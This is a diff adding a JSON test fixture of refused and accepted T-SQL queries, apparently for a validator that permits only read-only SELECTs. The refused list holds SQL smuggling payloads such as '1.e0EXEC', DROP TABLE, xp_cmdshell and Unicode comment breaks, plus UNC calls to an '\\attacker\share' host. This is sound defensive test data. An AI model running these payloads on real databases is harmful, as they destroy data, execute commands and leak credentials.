@@ -1,0 +1,338 @@
+{
+  "refused": [
+    [
+      "num1",
+      "SELECT 1.e0DELETE FROM dbo.t"
+    ],
+    [
+      "num2",
+      "SELECT 1.e0EXEC('DROP TABLE dbo.t')"
+    ],
+    [
+      "num3",
+      "SELECT 1.eEXEC('DROP TABLE dbo.t')"
+    ],
+    [
+      "num6",
+      "SELECT 1.e0SHUTDOWN"
+    ],
+    [
+      "num10",
+      "SELECT 0xDELETE FROM dbo.t"
+    ],
+    [
+      "num15",
+      "SELECT 1.e0EXEC xp_cmdshell"
+    ],
+    [
+      "fetch1",
+      "SELECT 1 ROWS FETCH NEXT FROM c"
+    ],
+    [
+      "fetch3",
+      "SELECT a FROM t ROW FETCH NEXT FROM c"
+    ],
+    [
+      "misc27",
+      "SELECT 1 ROWS FETCH NEXT FROM c ROWS FETCH PRIOR FROM c"
+    ],
+    [
+      "seq1",
+      "SELECT NEXT VALUE FOR dbo.seq"
+    ],
+    [
+      "seq2",
+      "SELECT NEXT VALUE FOR dbo.seq OVER (ORDER BY name) FROM sys.objects"
+    ],
+    [
+      "f3",
+      "SELECT NEXT VALUE FOR dbo.seq FROM sys.all_objects a CROSS JOIN sys.all_objects b"
+    ],
+    [
+      "misc31",
+      "SELECT CAST(NEXT VALUE FOR dbo.seq AS int)"
+    ],
+    [
+      "link1",
+      "SELECT * FROM lnk.master.sys.databases"
+    ],
+    [
+      "link2",
+      "SELECT * FROM [lnk].[db].[dbo].[t]"
+    ],
+    [
+      "xe1",
+      "SELECT * FROM sys.fn_xe_file_target_read_file('\\\\attacker\\share\\x*.xel', NULL, NULL, NULL)"
+    ],
+    [
+      "fs1",
+      "SELECT * FROM sys.dm_os_enumerate_filesystem('\\\\attacker\\share', '*')"
+    ],
+    [
+      "trc1",
+      "SELECT * FROM sys.fn_trace_gettable('\\\\attacker\\share\\x.trc', DEFAULT)"
+    ],
+    [
+      "aud1",
+      "SELECT * FROM sys.fn_get_audit_file('\\\\attacker\\share\\*', DEFAULT, DEFAULT)"
+    ],
+    [
+      "dblog1",
+      "SELECT * FROM sys.fn_dump_dblog(NULL,NULL,'DISK',1,'\\\\attacker\\share\\x.bak',DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT,DEFAULT)"
+    ],
+    [
+      "misc25",
+      "SELECT * FROM sys.dm_os_file_exists('\\\\attacker\\share\\x')"
+    ],
+    [
+      "hint1",
+      "SELECT * FROM t WITH ([XLOCK])"
+    ],
+    [
+      "hint2",
+      "SELECT * FROM t WITH (\"UPDLOCK\", [HOLDLOCK])"
+    ],
+    [
+      "misc32",
+      "SELECT * FROM t WITH ([TABLOCKX], [HOLDLOCK])"
+    ],
+    [
+      "orow1",
+      "SELECT * FROM [OPENROWSET]('SQLNCLI','Server=x;Trusted_Connection=yes','SELECT 1') a"
+    ],
+    [
+      "oq1",
+      "SELECT * FROM \"OPENQUERY\"(lnk, 'SELECT 1')"
+    ],
+    [
+      "ods1",
+      "SELECT * FROM [OPENDATASOURCE]('SQLNCLI','Data Source=x').db.dbo.t"
+    ],
+    [
+      "nosemi6",
+      "SELECT a FROM t x (SELECT 2)"
+    ],
+    [
+      "nosemi7",
+      "SELECT 1 x (SELECT * FROM t)"
+    ],
+    [
+      "cmt5",
+      "SELECT 1 --x\u2028EXEC('x')"
+    ],
+    [
+      "cmt6",
+      "SELECT 1 --x\u2029EXEC('x')"
+    ],
+    [
+      "cmt7",
+      "SELECT 1 --x\u0085EXEC('x')"
+    ],
+    [
+      "cmt8",
+      "SELECT 1 --x\u000bEXEC('x')"
+    ],
+    [
+      "cmt9",
+      "SELECT 1 --x\fEXEC('x')"
+    ],
+    [
+      "u4",
+      "SELECT 1 x\u00b2DELETE FROM t"
+    ],
+    [
+      "u5",
+      "SELECT 1 \uff24\uff25\uff2c\uff25\uff34\uff25 FROM t"
+    ],
+    [
+      "u7",
+      "SELECT 1 x\u2160EXEC('x')"
+    ],
+    [
+      "u8",
+      "SELECT 1 x\u00bdEXEC('x')"
+    ],
+    [
+      "u12",
+      "SELECT\u3000*\u3000FROM\u3000t"
+    ],
+    [
+      "u14",
+      "SELECT 1 x\ua7b5EXEC('x')"
+    ],
+    [
+      "e1",
+      "SELECT 1eEXEC('DROP TABLE dbo.t')"
+    ],
+    [
+      "e2",
+      "SELECT 1.5eEXEC('DROP TABLE dbo.t')"
+    ],
+    [
+      "e3",
+      "SELECT .5eEXEC('x')"
+    ],
+    [
+      "e4",
+      "SELECT $1.e0EXEC('x')"
+    ],
+    [
+      "e5",
+      "SELECT 1.e0SHUTDOWN WITH NOWAIT"
+    ],
+    [
+      "e6",
+      "SELECT name FROM sys.objects WHERE object_id > 1.e0EXEC('x')"
+    ],
+    [
+      "e7",
+      "WITH c AS (SELECT 1 a) SELECT * FROM c WHERE a = 1.e0EXEC('x')"
+    ],
+    [
+      "e8",
+      "SELECT 1.e0EXECUTE('x')"
+    ],
+    [
+      "e11",
+      "SELECT 1.e0COMMIT"
+    ],
+    [
+      "e12",
+      "SELECT 1.e0EXEC('INSERT dbo.t VALUES (1)')"
+    ],
+    [
+      "e16",
+      "SELECT 1.e0RECONFIGURE"
+    ],
+    [
+      "e18",
+      "SELECT 1.e0USE master"
+    ],
+    [
+      "e21",
+      "SELECT * FROM t WHERE a IN (1.e0EXEC('x'))"
+    ],
+    [
+      "f1",
+      "SELECT 1.e0EXEC('SELECT 2')"
+    ],
+    [
+      "f2",
+      "SELECT 1.e0EXEC('DELETE dbo.t') AT lnk"
+    ],
+    [
+      "f4",
+      "SELECT 1.E0EXEC('EXEC sp_configure ''xp_cmdshell'', 1')"
+    ],
+    [
+      "f5",
+      "SELECT 1.e0EXEC(N'SELECT 1')"
+    ],
+    [
+      "f6",
+      "SELECT 2.E1EXEC('x')"
+    ],
+    [
+      "misc19",
+      "SELECT * FROM t AS x OUTPUT"
+    ]
+  ],
+  "accepted": [
+    [
+      "fetch5",
+      "SELECT * FROM t ORDER BY a OFFSET 0 ROWS FETCH NEXT 5 ROWS ONLY"
+    ],
+    [
+      "hint5",
+      "SELECT * FROM t WITH (NOLOCK)"
+    ],
+    [
+      "hint6",
+      "SELECT * FROM t WITH (ROWLOCK, READPAST)"
+    ],
+    [
+      "hint8",
+      "SELECT * FROM t WITH (INDEX(ix), FORCESEEK)"
+    ],
+    [
+      "misc16",
+      "SELECT * FROM t1 x WITH (NOLOCK) JOIN t2 y WITH (NOLOCK) ON x.a = y.a"
+    ],
+    [
+      "cte1",
+      "WITH c AS (SELECT 1 a) SELECT * FROM c"
+    ],
+    [
+      "cte4",
+      "WITH c AS (SELECT 1 a), d AS (SELECT * FROM c) SELECT * FROM d UNION ALL SELECT * FROM c"
+    ],
+    [
+      "paren1",
+      "SELECT ((((1))))"
+    ],
+    [
+      "paren2",
+      "SELECT * FROM (SELECT * FROM (SELECT 1 a) x) y"
+    ],
+    [
+      "set1",
+      "SELECT 1 UNION SELECT 2 EXCEPT SELECT 3 INTERSECT SELECT 4"
+    ],
+    [
+      "q4",
+      "SELECT N'x' FROM t"
+    ],
+    [
+      "q8",
+      "SELECT [DELETE] FROM [INSERT]"
+    ],
+    [
+      "q10",
+      "SELECT 'it\u2019s' x"
+    ],
+    [
+      "misc3",
+      "SELECT * FROM t FOR BROWSE"
+    ],
+    [
+      "misc4",
+      "SELECT * FROM t FOR XML PATH, TYPE"
+    ],
+    [
+      "misc5",
+      "SELECT * FROM t FOR JSON AUTO"
+    ],
+    [
+      "misc9",
+      "SELECT * FROM OPENJSON(N'[1,2]')"
+    ],
+    [
+      "misc13",
+      "SELECT @@SPID, @@VERSION"
+    ],
+    [
+      "misc23",
+      "SELECT CONTEXT_INFO()"
+    ],
+    [
+      "misc24",
+      "SELECT SESSION_CONTEXT(N'k')"
+    ],
+    [
+      "misc30",
+      "SELECT IDENT_CURRENT('t')"
+    ],
+    [
+      "cmt1",
+      "SELECT 1 -- ; DELETE FROM t"
+    ],
+    [
+      "cmt2",
+      "SELECT 1 /* /* */ DELETE FROM t */"
+    ],
+    [
+      "cmt3",
+      "SELECT 1 /* /*/ */ EXEC('x') */"
+    ]
+  ]
+}
